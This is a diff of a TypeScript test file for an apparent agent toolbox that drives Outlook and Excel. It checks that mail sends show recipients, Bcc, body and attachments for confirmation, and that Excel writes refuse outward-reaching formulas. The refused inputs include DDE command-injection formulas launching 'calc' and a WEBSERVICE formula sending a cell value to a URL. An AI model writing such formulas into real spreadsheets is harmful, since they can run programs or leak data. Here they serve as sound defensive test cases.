@@ -6,7 +6,8 @@ import { describe, expect, test } from "bun:test";
 import { mkdirSync, mkdtempSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
-import { Office } from "../src/toolbox/extras/office";
+import { Office, REACHING_FUNCTIONS } from "../src/toolbox/extras/office";
+import SOURCE from "../src/toolbox/extras/office.cs.txt" with { type: "text" };
 import type { Caller } from "../src/toolbox/outputs";
 import { JUDGED } from "../src/toolbox/tooldef";
 
@@ -46,15 +47,17 @@ describe("Outlook", () => {
   });
 
   test("a draft sent by its id is asked about with its recipients, subject and files, and goes out only as shown", async () => {
-    const peeked = { from: "Me", to: "boss@example.com", cc: "", bcc: "hidden@example.net", subject: "Numbers", files: ["secrets.kdbx"], sent: false, summary: "boss@example.com\n\nhidden@example.net\nNumbers\nsecrets.kdbx" };
+    const peeked = { from: "Me", to: "Boss", cc: "", bcc: "hidden@example.net", subject: "Numbers", files: ["secrets.kdbx (2048 bytes)"], addresses: ["To boss@example.com", "Bcc hidden@example.net"], body: "Here are the numbers.", bodyLength: 21, sent: false, summary: "Boss\n\nhidden@example.net\nNumbers\naddress To boss@example.com\nbody 1a2b\nhtml 3c4d\nfile secrets.kdbx 2048 5e6f" };
     const { office, calls } = fake((_app, action) => (action === "peek" ? peeked : action === "draft" ? { entry: "E1", store: "S1", to: "", subject: "" } : { to: "boss@example.com", subject: "Numbers", left: true }));
     const made = await office.outlook(caller, { action: "draft", subject: "Numbers" });
     const id = made.text.match(/id (mail-\d+)/)![1]!;
     const facts = (await office.sendFacts(caller, { action: "send", id }))!;
-    expect(facts.about).toContain("To: boss@example.com");
+    expect(facts.about).toContain("To: Boss");
+    expect(facts.about).toContain("Addresses: To boss@example.com; Bcc hidden@example.net");
+    expect(facts.about).toContain("Body:\nHere are the numbers.");
     expect(facts.about).toContain("Bcc: hidden@example.net");
     expect(facts.about).toContain("Subject: Numbers");
-    expect(facts.about).toContain("Attached: secrets.kdbx");
+    expect(facts.about).toContain("Attached: secrets.kdbx (2048 bytes)");
     expect(facts.bind).toEqual({ mail: peeked.summary });
     expect(facts.target).toContain(peeked.summary);
     // Not judged (no question was shown): not sent.
@@ -64,6 +67,13 @@ describe("Outlook", () => {
     expect(calls.at(-1)).toMatchObject({ action: "send", query: { entry: "E1", store: "S1", expect: peeked.summary } });
     // Another caller's id is not found, so nothing is read for it.
     await refused(office.sendFacts({ ...caller, key: "task-other" }, { action: "send", id }), /no mail/);
+  });
+
+  test("a long body is shown by its start", async () => {
+    const body = "x".repeat(500);
+    const { office } = fake((_app, action) => (action === "peek" ? { from: "Me", to: "a@b.c", cc: "", bcc: "", subject: "S", files: [], addresses: ["To a@b.c"], body, bodyLength: 9000, sent: false, summary: "s" } : { entry: "E3", store: "S1", to: "", subject: "" }));
+    const id = (await office.outlook(caller, { action: "draft", subject: "S" })).text.match(/id (mail-\d+)/)![1]!;
+    expect((await office.sendFacts(caller, { action: "send", id }))!.about).toContain("Body (the first 500 of 9000 characters)");
   });
 
   test("a reply says whom it goes to", async () => {
@@ -81,8 +91,38 @@ describe("Excel", () => {
     for (const formula of ['=WEBSERVICE("https://example.com/?"&A1)', "=FILTERXML(B1,\"//a\")", '=RTD("x",,"y")', "=cmd|' /c calc'!A0", "+cmd|'/c calc'!A0", "='\\\\server\\share\\[b.xlsx]S'!A1", "='C:\\x\\[b.xlsx]S'!A1", "=[other.xlsx]Sheet1!A1", '=DDE("a","b","c")', "@WEBSERVICE(A1)"]) {
       await refused(office.excel(caller, { action: "write_range", values: [["ok", formula]] }), /reaches outside the workbook/);
     }
+    // A function named without its "(" is still called: MAP and LAMBDA take functions as values.
+    for (const formula of ["=MAP(A1:A3,WEBSERVICE)", "=_xlfn.WEBSERVICE(A1)", "=LET(f,RTD,f(\"x\",,\"y\"))"]) {
+      await refused(office.excel(caller, { action: "write_range", values: [[formula]] }), /reaches outside the workbook/);
+    }
     expect(calls).toHaveLength(0);
-    await office.excel(caller, { action: "write_range", values: [["=SUM(A1:A3)", "-5", "a | b", "=A1/2", "https://example.com"]] });
+    await office.excel(caller, { action: "write_range", values: [["=SUM(A1:A3)", "-5", "a | b", "=A1/2", "https://example.com", "=Call!A1", '="CALL me"']] });
     expect(calls.at(-1)!.action).toBe("write_range");
   });
+
+  test("opening and recalculating hand the helper the functions to look for", async () => {
+    const { office, calls } = fake((_app, action) => (action === "open" ? { name: "a.xlsx", sheets: [], started: false, readOnly: false } : { name: "a.xlsx" }));
+    writeFileSync(join(work, "a.xlsx"), "");
+    await office.excel(caller, { action: "open", path: "a.xlsx" });
+    await office.excel(caller, { action: "recalc" });
+    expect(calls.map((one) => [one.action, one.query.functions])).toEqual([["open", REACHING_FUNCTIONS.source], ["recalc", REACHING_FUNCTIONS.source]]);
+  });
+});
+
+describe.skipIf(process.platform !== "win32")("the helper's source", () => {
+  test("compiles as PowerShell compiles it, and reads the function list as .NET does", () => {
+    // Compiled only: nothing is run, so no Office program starts.
+    const script = [
+      "$ErrorActionPreference = 'Stop'",
+      "$in = New-Object IO.StreamReader([Console]::OpenStandardInput(), (New-Object Text.UTF8Encoding($false)))",
+      "$source = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($in.ReadLine()))",
+      "$pattern = $in.ReadLine()",
+      "Add-Type -TypeDefinition $source -ReferencedAssemblies System.Core, Microsoft.CSharp, System.Web.Extensions",
+      "$rule = New-Object Text.RegularExpressions.Regex($pattern, 'IgnoreCase')",
+      "'compiled ' + $rule.IsMatch('=MAP(A1,WEBSERVICE)') + ' ' + $rule.IsMatch('=Call!A1') + ' ' + $rule.IsMatch('=SUM(A1)')",
+    ].join("; ");
+    const ran = Bun.spawnSync(["powershell", "-NoProfile", "-NonInteractive", "-Command", script], { stdin: Buffer.from(`${Buffer.from(String(SOURCE)).toString("base64")}\n${REACHING_FUNCTIONS.source}\n`), stdout: "pipe", stderr: "pipe", windowsHide: true });
+    const errors = ran.stderr.toString().split("\n").filter((line) => /error|CS\d{4}/i.test(line)).slice(0, 5).join("\n");
+    expect([ran.stdout.toString().trim(), errors]).toEqual(["compiled True False False", ""]);
+  }, 120_000);
 });
